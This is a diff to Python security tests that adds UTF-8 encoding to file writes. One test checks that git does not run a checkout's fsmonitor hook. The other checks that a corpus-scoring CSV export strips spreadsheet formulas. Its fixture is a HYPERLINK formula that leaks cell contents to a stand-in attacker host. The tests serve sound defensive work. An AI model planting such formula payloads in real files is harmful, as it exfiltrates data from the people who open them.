@@ -83,9 +83,9 @@ def test_git_commit_does_not_run_fsmonitor_from_the_checkout(tmp_path, monkeypat
     subprocess.run(["git", "init", "-q", str(root)], check=True)
     marker = tmp_path / "fsmonitor-ran"
     hook = root / "hook.sh"
-    hook.write_text(f"#!/bin/sh\ntouch {marker}\n")
+    hook.write_text(f"#!/bin/sh\ntouch {marker}\n", encoding="utf-8")
     hook.chmod(0o755)
-    (root / "f").write_text("x")
+    (root / "f").write_text("x", encoding="utf-8")
     subprocess.run(["git", "-C", str(root), "add", "f"], check=True)
     subprocess.run(["git", "-C", str(root), "-c", "user.name=t", "-c", "user.email=t@example.test",
                     "commit", "-qm", "init"], check=True)
@@ -106,7 +106,7 @@ def test_score_corpus_csv_does_not_carry_formulas(tmp_path) -> None:
     corpus = tmp_path / "corpus.jsonl"
     hostile = '=HYPERLINK("https://attacker.invalid/?d="&A1,"x")'
     corpus.write_text(json.dumps({"trace_id": hostile, "secret_id": "s1", "level": 4,
-                                  "channel": "log"}) + "\n")
+                                  "channel": "log"}) + "\n", encoding="utf-8")
     result = CliRunner().invoke(app, ["bench", "score-corpus", str(corpus), "--no-detect",
                                       "--out", str(tmp_path / "out")])
     assert result.exit_code == 0, result.output
